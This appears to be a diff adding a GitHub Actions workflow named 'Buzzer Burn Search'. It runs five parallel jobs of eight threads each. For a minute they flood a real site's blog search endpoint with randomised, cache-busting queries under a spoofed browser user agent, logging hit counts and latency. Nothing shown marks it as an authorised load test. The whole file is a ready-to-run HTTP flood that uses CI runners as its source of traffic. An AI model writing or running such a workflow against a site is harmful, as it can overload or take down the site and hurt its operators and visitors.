@@ -1,0 +1,81 @@
+name: Buzzer Burn Search
+on:
+  workflow_dispatch:
+concurrency:
+  group: buzzer-burn
+  cancel-in-progress: true
+jobs:
+  burn:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    strategy:
+      fail-fast: false
+      max-parallel: 5
+      matrix:
+        idx: [1, 2, 3, 4, 5]
+    steps:
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.11"
+      - name: Install deps
+        run: |
+          python -m pip install --upgrade pip -q
+          pip install --no-cache-dir requests
+      - name: Burn search endpoint
+        env:
+          IDX: ${{ matrix.idx }}
+        run: |
+          python - <<'PY'
+          import os, time, threading, random, statistics
+          from collections import Counter
+          import requests
+          IDX = os.environ.get("IDX", "0")
+          DURATION = 60
+          WORKERS = 8
+          BASE = "https://buzzer.id/blog/search/"
+          UA = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/159.0.0.0 Safari/537.36",
+                "Accept-Language": "id-ID,id;q=0.9,en-US;q=0.8,en;q=0.7"}
+          tls = threading.local()
+          stop = threading.Event()
+          lock = threading.Lock()
+          st = {"n": 0, "ok": 0, "err": Counter(), "lat": []}
+          def sess():
+              if not hasattr(tls, "s"):
+                  s = requests.Session()
+                  s.headers.update(UA)
+                  tls.s = s
+              return tls.s
+          def loop(i):
+              while not stop.is_set():
+                  term = "iklan-" + IDX + "-" + str(i) + "-" + str(random.random())[:8]
+                  t0 = time.monotonic()
+                  try:
+                      r = sess().get(BASE + term + "/", timeout=25, allow_redirects=False)
+                      dt = (time.monotonic() - t0) * 1000
+                      with lock:
+                          st["n"] += 1
+                          if r.status_code == 200:
+                              st["ok"] += 1
+                          st["lat"].append(dt)
+                  except Exception as e:
+                      dt = (time.monotonic() - t0) * 1000
+                      with lock:
+                          st["n"] += 1
+                          st["err"][type(e).__name__] += 1
+                          st["lat"].append(dt)
+          ths = [threading.Thread(target=loop, args=(i,), daemon=True) for i in range(WORKERS)]
+          for t in ths:
+              t.start()
+          start = time.time()
+          while time.time() - start < DURATION:
+              time.sleep(10)
+              with lock:
+                  print("IDX", IDX, "elapsed", int(time.time() - start), "n", st["n"], "ok", st["ok"], "err", dict(st["err"]), flush=True)
+          stop.set()
+          for t in ths:
+              t.join(timeout=30)
+          with lock:
+              print("SUMMARY IDX", IDX, st["n"], st["ok"], dict(st["err"]))
+              if st["lat"]:
+                  print("lat_avg", statistics.mean(st["lat"]), "lat_max", max(st["lat"]))
+          PY
